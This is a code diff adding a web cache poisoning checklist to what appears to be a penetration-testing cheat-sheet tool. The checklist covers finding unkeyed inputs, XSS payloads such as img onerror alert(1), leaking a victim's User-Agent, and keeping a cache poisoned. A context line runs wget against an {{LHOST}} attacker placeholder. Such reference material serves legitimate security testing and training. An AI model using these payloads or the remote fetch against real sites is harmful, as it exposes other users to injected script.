@@ -79,6 +79,76 @@ os.system("wget http://{{LHOST}}/test-python")
 
 ##### END EXPLOITATION`
             },
+            {
+                title: "'web cache poisoning' attack",
+                explanation: "Use 'web-cache poisoning' to inject code into the cache of a web application, which can then be served to other users, leading to widespread exploitation",
+                language: "language-markdown",
+                command: "web cache poisoning # checks",
+                command_variation: `##### REFERENCE:
+# https://portswigger.net/web-security/web-cache-poisoning
+
+##### DESCRIPTION:
+Web cache poisoning is an advanced technique whereby an attacker exploits the behavior of a web server and cache so that a harmful HTTP response is served to other users. 
+
+##### START CHECKS
+# Web Cache Poisoning - Checklist
+
+## 1. Detecting a Cache
+
+- [ ] Look for cache indicators in responses: \`X-Cache: hit/miss\`, \`Age\`, \`Cache-Control\`
+- [ ] Send the same request twice - if \`X-Cache\` flips from \`miss\` to \`hit\`, the response is cached
+- [ ] Are there any custom JavaScript files that are being cached as well? (e.g. \`/resources/js/tracking.js\`, \`/js/geolocate.js?callback=setCountryCookie\`)
+- [ ] Note the \`Vary\` header - if present (e.g. \`Vary: User-Agent\`) > the cache will store different responses for different browsers. If \`Vary: User-Agent\` is present
+
+## 2. Setting Up Cache Busters
+
+- [ ] **Query param** -> add a unique param (e.g. \`/?cb=123\`) and confirm it returns \`X-Cache: miss\`
+- [ ] **Origin header** -> add \`Origin: https://random123.com\` (often unkeyed, forces a cache miss)
+- [ ] **Via header** -> add \`Via: random123\` (same idea - unkeyed by most caches)
+- [ ] **Param Miner** can auto-add cache busters for you (enabled by default)
+    - [ ] If one method doesn't work (query string is excluded from the key), try the others
+    - [ ] Always test with a cache buster first so you don't accidentally poison the live page
+
+## 3. Identifying Unkeyed Inputs
+
+Right-click request -> **Extensions -> Param Miner -> Guess params** ->
+
+- [ ] **Guess headers** (finds e.g. \`X-Forwarded-Host\`, \`X-Host\`)
+- [ ] **Guess cookie parameters** (finds e.g. \`fehost\`)
+- [ ] **Guess GET parameters** (finds e.g. \`utm_content\`)
+> TODO = CHECK - [ ] **Param cloaking** (finds if unkeyed params can override keyed ones with \`;\`) 
+
+View results -> **Extensions -> Installed -> Param Miner -> Output**
+
+Additionally, check manually:
+- [ ] **Query string excluded from key** -> send \`/?random=test\`, remove cache buster, check if \`/\` serves the same cached response
+- [ ] **Duplicate Host header** -> add a second \`Host:\` header, check if it's accepted
+- [ ] For every finding: confirm the unkeyed value is **reflected** somewhere in the response
+
+## 4. Analysing the Reflection
+
+- [ ] Identify **where** the value lands: \`<script src="...">\`, JS object, HTML attribute, HTML body
+- [ ] Identify **what characters** are allowed (test \`"\`, \`'\`, \`<\`, \`>\`, \`/\`)
+- [ ] Check if output is encoded/escaped or reflected raw
+
+## 5. Building the Payload
+
+- [ ] Match the payload to the reflection context:
+  - **Script src** -> \`"></script><img src=x onerror=alert(1)>\`
+  - **JS/JSON object** -> \`"}</script><img src=x onerror=alert(1)>\`
+  - **HTML attribute** -> \`'/><img src=x onerror=alert(1)>\`
+- [ ] If \`Vary: User-Agent\` -> leak the victim's UA first (post \`<img src=COLLABORATOR>\` in comments), then replay with that UA
+- [ ] If unkeyed param like \`utm_content\` exists -> try **parameter cloaking** with \`;\` to override keyed params (e.g. \`&utm_content=x;callback=alert(1)\`)
+
+## 6. Poisoning the Cache
+
+- [ ] Remove all cache busters (\`Origin\`, \`Via\`, extra query params)
+- [ ] Send the crafted request repeatedly until \`X-Cache: hit\`
+- [ ] Verify by opening the page in **private/incognito** without any extra headers
+- [ ] If the cache has a short TTL, keep resending to maintain the poisoned state
+
+##### END CHECKS`
+            },
             // {
             //     title: "'<...>' attack",
             //     explanation: "Use '' to ...",
